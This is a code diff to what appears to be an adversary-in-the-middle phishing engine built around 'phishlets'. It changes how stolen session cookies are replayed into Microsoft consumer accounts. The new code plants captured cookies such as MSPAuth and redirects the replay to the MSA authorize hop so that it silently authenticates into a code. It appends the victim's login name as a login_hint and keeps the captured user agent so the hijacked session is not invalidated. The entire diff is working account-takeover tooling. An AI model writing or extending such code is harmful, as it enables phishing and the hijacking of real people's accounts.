@@ -1220,7 +1220,19 @@ class Engine extends EventEmitter {
     const ctx = this.buildLiveContext(id);
     const session = ctx.session;
     const compiled = (this.proxy && this.proxy.phishlets || []).find((p) => p.name === session.phishlet);
-    const target = this.originTarget(session, compiled);
+    // Where the app itself would land (also the onAppDomain yardstick).
+    const app = this.originTarget(session, compiled);
+    // A consumer jar must not boot the app cold: outlook.cloud.microsoft then
+    // composes its own authorize on the work-only `organizations` tenant and
+    // paints the account picker. buildLiveContext already retargeted this to the
+    // MSA front's authorize (the exact hop the app makes after a real login), so
+    // put that same hop back on its original host - the planted MSPAuth then
+    // silent-auths into a code.
+    let target = app;
+    if (ctx.consumer && ctx.target && ctx.target.path) {
+      const real = this.originHostOf(ctx.target.host, compiled);
+      if (real) target = { host: real, path: ctx.target.path };
+    }
     if (!target.host) throw new Error('phishlet has no upstream host to replay into');
 
     const cookies = [];
@@ -1238,11 +1250,16 @@ class Engine extends EventEmitter {
     }
     // How many of those the first page will actually see, and how many the jar
     // carries for hosts we never visit (reported, not fatal).
-    const appDomain = target.host.split('.').slice(-2).join('.');
+    const appDomain = app.host.split('.').slice(-2).join('.');
     const onTarget = cookies.filter((c) => {
       const h = placementHost(c);
       return h === target.host || (h && target.host.endsWith(`.${h}`));
     }).length;
+    let url = `https://${target.host}${target.path}`;
+    if (ctx.consumer) {
+      const who = this.loginName(id);
+      if (who) url += (url.includes('?') ? '&' : '?') + 'login_hint=' + encodeURIComponent(who);
+    }
     console.log(`[origin] ${String(id).slice(0, 8)} ${session.phishlet} -> ${target.host} plant=${cookies.length} onTarget=${onTarget} dropped=${dropped}`);
     return {
       session,
@@ -1253,7 +1270,7 @@ class Engine extends EventEmitter {
         const h = placementHost(c);
         return h && (h === appDomain || h.endsWith(`.${appDomain}`));
       }).length,
-      url: `https://${target.host}${target.path}`,
+      url,
       host: target.host,
       baseDomain: this.baseDomain,
       // The captured UA is not cosmetic: a mismatch invalidates the session on
